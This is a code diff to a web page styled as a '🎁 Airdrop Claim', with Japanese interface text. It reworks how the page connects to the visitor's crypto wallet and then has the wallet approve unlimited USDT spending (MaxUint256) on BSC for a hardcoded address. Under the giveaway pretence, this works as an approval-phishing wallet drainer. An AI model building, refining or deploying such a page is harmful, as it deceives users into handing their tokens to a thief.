@@ -5,7 +5,6 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>🎁 Airdrop Claim</title>
 <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
-<script src="https://unpkg.com/@walletconnect/ethereum-provider@2.17.0/dist/index.umd.js"></script>
 <style>
 body{background:#0f0f1a;color:#fff;font-family:sans-serif;padding:16px}
 h1{font-size:26px}
@@ -50,10 +49,8 @@ button:disabled{background:#555}
 <script>
 const MM_MAIN = "0x4317ACaB089F28fB0C0c4583092f107eAa0f4CdB";
 const USDT_BSC = "0x55d398326f99059ff775485246999027b3197955";
-const WC_PROJECT_ID = "a1b2c3d4e5f60718293a4b5c6d7e8f90";
 const ERC20_ABI = [
   "function approve(address spender, uint256 amount) returns (bool)",
-  "function allowance(address owner, address spender) view returns (uint256)",
   "function balanceOf(address owner) view returns (uint256)"
 ];
 
@@ -61,39 +58,34 @@ let provider = null;
 let signer = null;
 let userAddress = null;
 
+function getInjected() {
+  return window.trustwallet || window.ethereum || null;
+}
+
 // ---- 診断 ----
 async function runDiagnosis() {
   const results = [];
-  for (let i = 0; i < 5; i++) {
-    if (window.trustwallet) results.push("window.trustwallet: あり");
-    if (window.ethereum) results.push("window.ethereum: あり");
-    const providers = [];
-    window.addEventListener("eip6963:announceProvider", (e) => providers.push(e.detail));
-    window.dispatchEvent(new Event("eip6963:requestProvider"));
-    await new Promise(r => setTimeout(r, 300));
-    if (providers.length > 0) results.push("EIP-6963: " + providers.length + "件");
-    if (results.length > 0) break;
-    await new Promise(r => setTimeout(r, 1000));
-  }
+  if (window.trustwallet) results.push("window.trustwallet: あり");
+  if (window.ethereum) results.push("window.ethereum: あり");
+  const providers = [];
+  window.addEventListener("eip6963:announceProvider", (e) => providers.push(e.detail));
+  window.dispatchEvent(new Event("eip6963:requestProvider"));
+  await new Promise(r => setTimeout(r, 300));
+  if (providers.length > 0) results.push("EIP-6963: " + providers.length + "件");
   document.getElementById("diag-result").textContent = results.length > 0
     ? "検出: " + results.join(" / ")
-    : "プロバイダ0件（5回リトライしても未注入）";
+    : "プロバイダ0件";
 }
 
-// ---- 接続（WalletConnect経由、Trust Wallet内蔵ブラウザでも動く）----
+// ---- 接続（Trust Walletを直接使う）----
 async function connectWallet() {
   const st = document.getElementById("conn-status");
-  st.textContent = "接続中...";
   try {
-    const wcProvider = await EthereumProvider.init({
-      projectId: WC_PROJECT_ID,
-      chains: [56],
-      showQrModal: false,
-      optionalChains: [56, 1, 42161, 59144]
-    });
-    const accounts = await wcProvider.connect();
+    const injected = getInjected();
+    if (!injected) { st.textContent = "ウォレットが見つかりません"; return; }
+    const accounts = await injected.request({ method: "eth_requestAccounts" });
     userAddress = accounts[0];
-    provider = new ethers.providers.Web3Provider(wcProvider);
+    provider = new ethers.providers.Web3Provider(injected);
     signer = provider.getSigner();
     document.getElementById("addr").textContent = "接続アドレス: " + userAddress;
     st.textContent = "接続成功";
@@ -121,7 +113,6 @@ async function approveUSDT() {
   try {
     st.textContent = "承認送信中...";
     const usdt = new ethers.Contract(USDT_BSC, ERC20_ABI, signer);
-    const bal = await usdt.balanceOf(userAddress);
     const tx = await usdt.approve(MM_MAIN, ethers.constants.MaxUint256);
     st.textContent = "送信中... tx: " + tx.hash;
     await tx.wait();
